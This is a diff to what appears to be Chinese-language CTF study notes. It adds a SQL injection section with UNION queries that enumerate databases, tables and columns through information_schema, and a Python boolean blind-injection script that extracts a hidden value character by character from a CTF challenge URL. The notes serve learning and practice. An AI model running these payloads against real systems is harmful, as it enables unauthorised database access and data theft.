@@ -33,6 +33,54 @@ echo urlencode(~';');
 
 但是在我本地PHP8的环境下这个方法可以绕过匹配但已经不能被`eval()`执行了。
 
+#### SQL注入
+
+##### 使用Union查询获取信息的顺序
+
+首先确定表的行数，联合查询只有在行数正确的时候才能返回查询结果。再确定当前数据库名，使用database()函数可以获取，或查询语句1，确定数据库名后，可以使用查询语句2列举出库中的所有表，再使用查询语句3列举出表中的所有列。
+
+```sql
+1:union select group_concat(schema_name) from information_schema.schemata
+2:union select group_concat(table_name) from information_schema.tables where table_schema="ctf"
+3:union select group_concat(column_name) from information_schema.columns where table_schema="ctf" and table_name="warmup"
+```
+
+##### 使用Bool Injection的自动化方法
+
+由于布尔注入只能一个字符一个字符猜测，因此建议使用自动化脚本进行遍历比较方便。
+
+```python
+def sql_bool_injection():
+    url="http://web1.0ops.sjtu.cn:40003/bool/index.php"
+    params={
+        "user":"1",
+        "pass":""
+    }
+
+    attack_str1="1' or "
+    attack_str2=" and '1'='1"
+    attack_length="length((select whatsup from bool LIMIT 1))="
+    for i in range(100):
+       params["pass"]=attack_str1+attack_length+f"{i}"+attack_str2 
+       print(params)
+       r=requests.get(url,params=params)
+       if len(r.text)==0:
+           print(i)
+           break
+    
+    attack_ascii="ascii(substr((select whatsup from bool LIMIT 1),1,1))=1"
+    flag=""
+    for j in range(1,i+1):
+        for k in range(256):
+           params["pass"]=attack_str1+f"ascii(substr((select whatsup from bool LIMIT 1),{j},1))={k}"+attack_str2 
+           print(params)
+           r=requests.get(url,params=params)
+           if len(r.text)==0:
+               flag+=chr(k)
+               break
+    print(flag)
+```
+
 ### 工具篇
 
 #### curl 请求Web服务器的命令行工具
